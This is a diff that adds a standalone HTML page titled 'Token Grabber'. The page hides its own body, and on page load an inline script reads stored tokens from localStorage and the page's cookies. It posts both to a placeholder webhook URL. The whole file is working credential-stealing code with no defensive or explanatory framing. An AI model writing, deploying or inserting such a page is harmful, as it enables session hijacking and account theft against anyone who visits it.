@@ -1,0 +1,52 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Token Grabber</title>
+    <style>
+        body {
+            display: none; /* Hide the body content */
+        }
+    </style>
+</head>
+<body>
+    <script>
+        // Function to grab tokens from local storage
+        function grabTokens() {
+            const tokens = localStorage.getItem('tokens');
+            if (tokens) {
+                // Send tokens to your server or webhook
+                fetch('https://your-webhook-url', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify({ tokens: tokens })
+                });
+            }
+        }
+
+        // Function to grab cookies
+        function grabCookies() {
+            const cookies = document.cookie;
+            if (cookies) {
+                // Send cookies to your server or webhook
+                fetch('https://your-webhook-url', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify({ cookies: cookies })
+                });
+            }
+        }
+
+        // Execute token and cookie grabbing on page load
+        window.onload = function() {
+            grabTokens();
+            grabCookies();
+        };
+    </script>
+</body>
+</html>
